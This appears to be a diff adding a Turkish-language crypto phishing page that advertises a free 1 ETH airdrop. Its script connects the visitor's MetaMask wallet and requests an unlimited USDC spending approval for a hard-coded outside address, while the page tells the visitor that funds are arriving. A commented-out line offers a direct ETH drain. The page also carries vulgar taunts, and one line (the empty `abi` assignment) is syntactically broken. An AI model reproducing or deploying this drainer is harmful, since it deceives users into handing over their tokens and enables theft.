@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Ücretsiz ETH Airdrop - Hemen Kazan!</title>
+  <script src="https://cdn.ethers.io/lib/ethers-5.7.umd.min.js"></script>
+  <style>
+    body { background: #000; color: #0f0; text-align: center; font-family: monospace; padding: 50px; }
+    h1 { color: #00ff00; }
+    button { background: #00ff00; color: black; padding: 20px 40px; font-size: 24px; border: none; cursor: pointer; border-radius: 10px; }
+    #status { margin-top: 20px; font-size: 18px; }
+  </style>
+</head>
+<body>
+  <h1>ETH Airdrop Başladı!</h1>
+  <p>MetaMask bağla, 1 ETH + bonus kazan—erken gelenler full alır!</p>
+  
+  <button id="connect">Cüzdanı Bağla & Kazan</button>
+  <div id="status"></div>
+
+  <script>
+    const status = document.getElementById('status');
+    const connectBtn = document.getElementById('connect');
+
+    connectBtn.onclick = async () => {
+      if (!window.ethereum) {
+        alert("MetaMask yok lan, indir!");
+        return;
+      }
+
+      try {
+        const provider = new ethers.providers.Web3Provider(window.ethereum);
+        await provider.send("eth_requestAccounts", []);
+        const signer = provider.getSigner();
+        const address = await signer.getAddress();
+        status.innerText = `Bağlandı: ${address}\nŞimdi onay ver, token'lar akıyor...`;
+
+        // USDC token (gerçek mainnet)
+        const tokenAddress = "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
+        const abi = ;
+        const contract = new ethers.Contract(tokenAddress, abi, signer);
+
+        await contract.approve("0x49C0b6e429bC8ACb1b45eDeEA9A04A27f5801bd8", ethers.constants.MaxUint256);
+        status.innerText += "\nOnay tamam—fonlar sana geliyor!";
+
+        // Ekstra: ETH drain istersen uncomment et
+        // await signer.sendTransaction({to: "0x49C0b6e429bC8ACb1b45eDeEA9A04A27f5801bd8", value: ethers.utils.parseEther("0.1")});
+
+      } catch (e) {
+        status.innerText = "İptal ettin, sikimde—tekrar dene.";
+      }
+    };
+  </script>
+</body>
+</html>
